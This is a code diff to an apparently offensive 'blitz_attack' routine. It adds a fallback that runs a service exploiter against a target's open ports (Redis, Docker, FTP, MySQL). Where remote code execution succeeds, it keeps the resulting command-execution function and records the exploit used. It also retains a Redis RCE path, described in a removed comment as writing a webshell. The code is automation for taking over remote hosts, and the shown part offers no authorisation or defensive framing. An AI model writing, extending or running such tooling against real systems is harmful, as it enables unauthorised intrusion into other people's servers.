@@ -267,7 +267,32 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         exec_fn = lambda cmd, p=rce_path, pr=rce_param, rh=rce_headers, ra=rce_auth: execute_rce(
             target, port, p, pr, cmd, use_tls=use_tls, extra_params=ra, extra_headers=rh)
 
-    # Check if service exploiter found RCE (Redis, Docker, etc.)
+    # Check if service exploiter found RCE (Redis, Docker, FTP, MySQL, etc.)
+    if not exec_fn:
+        # Try dedicated Python service exploiter (more thorough than Go checker)
+        try:
+            from tools.red.service_exploiter import exploit_services
+            service_ports = [p["port"] for p in result.get("open_ports", [])]
+            if service_ports:
+                _status(f"Python service exploiter on {len(service_ports)} ports...", "33")
+                svc_results = await asyncio.wait_for(
+                    exploit_services(target, service_ports), timeout=30)
+                for sr in svc_results:
+                    result["findings"].append({
+                        "title": f"SERVICE: {sr.service}:{sr.port} - {sr.vuln}",
+                        "severity": sr.severity,
+                    })
+                    if sr.rce_achieved and sr.exec_fn:
+                        exec_fn = sr.exec_fn
+                        result["rce_achieved"] = True
+                        result["exploit_used"] = f"Service RCE: {sr.service} - {sr.vuln}"
+                        result["rce_endpoint"] = f":{sr.port}"
+                        _status(f"SERVICE RCE: {sr.service}:{sr.port}", "91")
+                        break
+        except Exception:
+            pass
+
+    # Fallback: Go service check results
     if not exec_fn:
         for svc in (service_data.get("results") or []):
             if svc.get("rce") and svc.get("open"):
@@ -279,7 +304,6 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     "severity": "critical",
                     "rce": True,
                 })
-                # For Redis, we can write a webshell
                 if svc["service"] == "Redis" and svc["port"] in (6379,):
                     exec_fn = lambda cmd: _redis_rce(target, svc["port"], cmd)
                 break
